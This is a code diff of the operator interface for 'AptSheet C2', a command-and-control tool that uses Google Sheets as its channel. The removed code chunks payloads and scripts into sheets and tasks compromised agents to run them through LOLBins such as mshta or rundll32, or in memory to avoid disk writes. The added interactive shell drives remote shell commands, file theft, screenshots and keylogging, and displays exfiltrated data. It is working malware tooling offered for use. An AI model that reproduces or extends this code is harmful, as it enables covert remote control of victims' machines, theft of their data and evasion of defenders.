-            print(f"\n[!] Agent not found: {agent_id}\n")
-            return
-
-        print(f"\n[*] Uploading payload to Google Sheets...")
-        print(f"    Agent:    {agent.get('Hostname')} ({agent.get('Agent_ID')[:8]})")
-        print(f"    Payload:  {payload_path}")
-        print(f"    Method:   {lolbin_method}")
+    def _display_result(self, session_id: str):
+        """Display task result"""
+        from server.file_reconstructor import FileReconstructor
+        from server.agent_session import AgentSession
 
         try:
-            # Read payload file
-            with open(payload_path, 'rb') as f:
-                payload_bytes = f.read()
-
-            # Calculate hash
-            payload_hash = hashlib.sha256(payload_bytes).hexdigest()
-            payload_size = len(payload_bytes)
-
-            print(f"    Size:     {payload_size} bytes ({payload_size / 1024:.2f} KB)")
-            print(f"    SHA256:   {payload_hash[:32]}...")
-
-            # Encode payload
-            payload_encoded = base64.b64encode(payload_bytes).decode('utf-8')
-
-            # Chunk payload
-            chunks = []
-            for i in range(0, len(payload_encoded), CHUNK_SIZE):
-                chunk = payload_encoded[i:i + CHUNK_SIZE]
-                chunks.append(chunk)
-
-            total_chunks = len(chunks)
-            # Generate session ID
-            import uuid
-            session_id = f"payload_{uuid.uuid4().hex[:12]}"
-
-            print(f"    Chunks:   {total_chunks}")
-            print(f"    Session:  {session_id}")
-
-            # Upload chunks to agent's sheet
-            sheet_manager = AgentSheetManager(C2_CREDENTIALS, agent.get('Sheet_ID'))
-
-            for idx, chunk in enumerate(chunks):
-                timestamp = get_timestamp()
-                # Store metadata in first chunk
-                metadata = f"filename:{os.path.basename(payload_path)}|hash:{payload_hash}" if idx == 0 else ""
-
-                sheet_manager.write_exfil_chunk(
-                    timestamp=timestamp,
-                    session_id=session_id,
-                    chunk_index=idx,
-                    total_chunks=total_chunks,
-                    payload=chunk,
-                    data_type=f"payload|{metadata}"
-                )
-
-                if (idx + 1) % 10 == 0:
-                    print(f"    Progress: {idx + 1}/{total_chunks} chunks uploaded")
-
-            print(f"[+] Payload uploaded to Google Sheets successfully!")
-
-            # Create execute_payload task
-            task_id = generate_task_id()
-            task_args = f"{session_id}|{lolbin_method}"
-
+            agent = self.current_agent
             session = AgentSession(
-                agent_id=agent.get('Agent_ID'),
-                sheet_id=agent.get('Sheet_ID'),
-                hostname=agent.get('Hostname'),
-                os_info=agent.get('OS'),
-                first_seen=agent.get('First_Seen')
+                agent_id=agent['agent_id'],
+                sheet_id=agent['sheet_id'],
+                hostname=agent['hostname'],
+                os_info=agent['os_info'],
+                first_seen=agent['first_seen']
             )
 
-            session.create_task(task_id, 'execute_payload', task_args, get_timestamp())
+            exfil_data = session.get_exfil_data()
+            session_chunks = [c for c in exfil_data if c.get('Session_ID') == session_id]
 
-            print(f"[+] Execution task created")
-            print(f"    Task ID:  {task_id}")
-            print(f"    Command:  execute_payload")
-            print(f"    Args:     {task_args}")
-            print(f"\n[*] Agent will download from Sheets and execute on next poll\n")
+            if not session_chunks:
+                print(f"{Style.WARNING} {Style.warning('No data found for session')}")
+                return
 
-        except Exception as e:
-            print(f"\n[!] Upload failed: {e}\n")
+            reconstructor = FileReconstructor()
+            result_text = reconstructor.reconstruct_text(session_id, session_chunks)
 
-    def upload_script(self, agent_id: str, script_path: str, script_type: str = 'python'):
-        """
-        Upload script to agent's sheet for memory execution
-
-        Args:
-            agent_id: Target agent ID
-            script_path: Local path to script file
-            script_type: Script type (python, powershell, bash)
-        """
-        if not os.path.exists(script_path):
-            print(f"\n[!] Script file not found: {script_path}\n")
-            return
-
-        # Find agent
-        agents = self.master_manager.get_all_agents()
-        agent = None
-        for a in agents:
-            if a.get('Agent_ID', '').startswith(agent_id):
-                agent = a
-                break
-
-        if not agent:
-            print(f"\n[!] Agent not found: {agent_id}\n")
-            return
-
-        print(f"\n[*] Uploading script to Google Sheets...")
-        print(f"    Agent:  {agent.get('Hostname')} ({agent.get('Agent_ID')[:8]})")
-        print(f"    Script: {script_path}")
-        print(f"    Type:   {script_type}")
-
-        try:
-            # Read script
-            with open(script_path, 'rb') as f:
-                script_bytes = f.read()
-
-            script_size = len(script_bytes)
-            print(f"    Size:   {script_size} bytes")
-
-            # Encode
-            script_encoded = base64.b64encode(script_bytes).decode('utf-8')
-
-            # Chunk
-            chunks = []
-            for i in range(0, len(script_encoded), CHUNK_SIZE):
-                chunk = script_encoded[i:i + CHUNK_SIZE]
-                chunks.append(chunk)
-
-            total_chunks = len(chunks)
-            # Generate session ID
-            import uuid
-            session_id = f"script_{uuid.uuid4().hex[:12]}"
-
-            print(f"    Chunks:  {total_chunks}")
-            print(f"    Session: {session_id}")
-
-            # Upload chunks
-            sheet_manager = AgentSheetManager(C2_CREDENTIALS, agent.get('Sheet_ID'))
-
-            for idx, chunk in enumerate(chunks):
-                timestamp = get_timestamp()
-                sheet_manager.write_exfil_chunk(
-                    timestamp=timestamp,
-                    session_id=session_id,
-                    chunk_index=idx,
-                    total_chunks=total_chunks,
-                    payload=chunk,
-                    data_type="script"
-                )
-
-            print(f"[+] Script uploaded to Google Sheets successfully!")
-
-            # Create execute_script task
-            task_id = generate_task_id()
-            task_args = f"{session_id}|{script_type}"
-
-            session = AgentSession(
-                agent_id=agent.get('Agent_ID'),
-                sheet_id=agent.get('Sheet_ID'),
-                hostname=agent.get('Hostname'),
-                os_info=agent.get('OS'),
-                first_seen=agent.get('First_Seen')
-            )
-
-            session.create_task(task_id, 'execute_script', task_args, get_timestamp())
-
-            print(f"[+] Execution task created (memory-only)")
-            print(f"    Task ID: {task_id}")
-            print(f"\n[*] Script will execute in memory (no disk writes)\n")
+            print(f"\n{Style.BOLD}{Style.BRIGHT_CYAN}{'═' * 70}{Style.RESET}")
+            print(f"{Style.BOLD}{Style.BRIGHT_WHITE}  {Style.FILE} RESULT{Style.RESET}")
+            print(f"{Style.BOLD}{Style.BRIGHT_CYAN}{'═' * 70}{Style.RESET}")
+            print(result_text)
+            print(f"{Style.BOLD}{Style.BRIGHT_CYAN}{'═' * 70}{Style.RESET}\n")
 
         except Exception as e:
-            print(f"\n[!] Upload failed: {e}\n")
+            print(f"{Style.CROSS} {Style.error(f'Error displaying result: {e}')}")
+
+    def cmd_clear(self, args=None):
+        """Clear screen"""
+        import os
+        os.system('clear' if os.name != 'nt' else 'cls')
+        self.show_banner()
+
+    def cmd_exit(self, args=None):
+        """Exit CLI"""
+        print(f"\n{Style.GHOST} {Style.BRIGHT_MAGENTA}Exiting... Stay stealthy! {Style.SKULL}{Style.RESET}\n")
+        self.running = False
+
+    def run(self):
+        """Main CLI loop"""
+        self.cmd_clear()
+
+        while self.running:
+            try:
+                user_input = input(self.get_prompt()).strip()
+
+                if not user_input:
+                    continue
+
+                parts = user_input.split()
+                command = parts[0].lower()
+                args = parts[1:] if len(parts) > 1 else []
+
+                # Dispatch
+                if command in ['exit', 'quit']:
+                    self.cmd_exit()
+                elif command == 'help':
+                    self.cmd_help()
+                elif command == 'agents':
+                    self.cmd_agents()
+                elif command == 'use':
+                    self.cmd_use(args)
+                elif command == 'back':
+                    self.cmd_back()
+                elif command == 'info':
+                    self.cmd_info()
+                elif command == 'shell':
+                    self.cmd_shell(args)
+                elif command == 'download':
+                    self.cmd_download(args)
+                elif command == 'sysinfo':
+                    self.cmd_sysinfo()
+                elif command == 'screenshot':
+                    self.cmd_screenshot(args)
+                elif command == 'keylog_start':
+                    self.cmd_keylog_start()
+                elif command == 'keylog_stop':
+                    self.cmd_keylog_stop()
+                elif command == 'keylog_dump':
+                    self.cmd_keylog_dump()
+                elif command == 'ls':
+                    self.cmd_ls(args)
+                elif command == 'pwd':
+                    self.cmd_pwd()
+                elif command == 'stats':
+                    self.cmd_stats()
+                elif command == 'clear':
+                    self.cmd_clear()
+                else:
+                    print(f"{Style.CROSS} {Style.error('Unknown command:')} {command}")
+                    print(f"{Style.INFO} {Style.dim('Type')} {Style.BRIGHT_CYAN}help{Style.RESET} {Style.dim('for available commands')}")
+
+            except KeyboardInterrupt:
+                print(f"\n{Style.INFO} {Style.dim('Use')} {Style.BRIGHT_CYAN}exit{Style.RESET} {Style.dim('to quit')}")
+            except EOFError:
+                self.cmd_exit()
+            except Exception as e:
+                print(f"{Style.CROSS} {Style.error(f'Error: {e}')}")
 
 
 def main():
-    """Main CLI entry point"""
-    parser = argparse.ArgumentParser(
-        description='AptSheet C2 CLI - Command & Control Interface',
-        formatter_class=argparse.RawDescriptionHelpFormatter,
-        epilog='''
-Commands:
-  list                List all registered agents
-  show AGENT_ID       Show detailed info for an agent
-  task AGENT_ID       Create task for agent
-  retrieve            Retrieve and reconstruct files
-  files               List reconstructed files
-  upload-payload      Upload payload via Google Sheets for LOLBin execution
-  upload-script       Upload script via Google Sheets for memory execution
-
-Examples:
-  # List all agents
-  python cli.py list
-
-  # Show agent details
-  python cli.py show a1b2c3d4
-
-  # Task agent to download file
-  python cli.py task a1b2c3d4 download /etc/hosts
-
-  # Task agent to run shell command
-  python cli.py task a1b2c3d4 shell "whoami"
-
-  # Task agent to capture screenshot
-  python cli.py task a1b2c3d4 screenshot screenshot.png
-
-  # Task agent to start keylogger
-  python cli.py task a1b2c3d4 keylog_start
-
-  # Task agent to stop keylogger
-  python cli.py task a1b2c3d4 keylog_stop
-
-  # Task agent to dump captured keystrokes
-  python cli.py task a1b2c3d4 keylog_dump
-
-  # Upload payload via Google Sheets (then execute via LOLBin)
-  python cli.py upload-payload a1b2c3d4 payload.exe --method mshta
-
-  # Upload script for memory execution (no disk writes)
-  python cli.py upload-script a1b2c3d4 script.py --type python
-
-  # Retrieve files from all agents
-  python cli.py retrieve
-
-  # Retrieve files from specific agent
-  python cli.py retrieve --agent a1b2c3d4
-
-  # List reconstructed files
-  python cli.py files
-        '''
-    )
-
-    subparsers = parser.add_subparsers(dest='command', help='Command to execute')
-
-    # list command
-    subparsers.add_parser('list', help='List all agents')
-
-    # show command
-    show_parser = subparsers.add_parser('show', help='Show agent details')
-    show_parser.add_argument('agent_id', help='Agent ID (can be partial)')
-
-    # task command
-    task_parser = subparsers.add_parser('task', help='Create task for agent')
-    task_parser.add_argument('agent_id', help='Agent ID (can be partial)')
-    task_parser.add_argument('cmd', help='Command (download, shell, sysinfo, ls, pwd, screenshot, keylog_start, keylog_stop, keylog_dump)')
-    task_parser.add_argument('args', nargs='?', default='', help='Command arguments')
-
-    # retrieve command
-    retrieve_parser = subparsers.add_parser('retrieve', help='Retrieve and reconstruct files')
-    retrieve_parser.add_argument('--agent', help='Specific agent ID (optional)')
-
-    # files command
-    subparsers.add_parser('files', help='List reconstructed files')
-
-    # upload-payload command
-    upload_payload_parser = subparsers.add_parser('upload-payload',
-                                                   help='Upload payload via Google Sheets')
-    upload_payload_parser.add_argument('agent_id', help='Agent ID (can be partial)')
-    upload_payload_parser.add_argument('payload_path', help='Path to payload file')
-    upload_payload_parser.add_argument('--method', default='auto',
-                                      help='LOLBin method (mshta, rundll32, auto, etc.)')
-
-    # upload-script command
-    upload_script_parser = subparsers.add_parser('upload-script',
-                                                 help='Upload script via Google Sheets (memory execution)')
-    upload_script_parser.add_argument('agent_id', help='Agent ID (can be partial)')
-    upload_script_parser.add_argument('script_path', help='Path to script file')
-    upload_script_parser.add_argument('--type', default='python',
-                                     choices=['python', 'powershell', 'bash'],
-                                     help='Script type')
-
-    args = parser.parse_args()
-
-    if not args.command:
-        parser.print_help()
-        return
-
-    cli = C2CLI()
-
-    # Execute command
-    if args.command == 'list':
-        cli.list_agents()
-
-    elif args.command == 'show':
-        cli.show_agent(args.agent_id)
-
-    elif args.command == 'task':
-        cli.task_agent(args.agent_id, args.cmd, args.args)
-
-    elif args.command == 'retrieve':
-        cli.retrieve_files(args.agent)
-
-    elif args.command == 'upload-payload':
-        cli.upload_payload(args.agent_id, args.payload_path, args.method)
-
-    elif args.command == 'upload-script':
-        cli.upload_script(args.agent_id, args.script_path, args.type)
-
-    elif args.command == 'files':
-        cli.list_files()
+    """Entry point"""
+    cli = AptSheetCLI()
+    cli.run()
 
 
 if __name__ == '__main__':
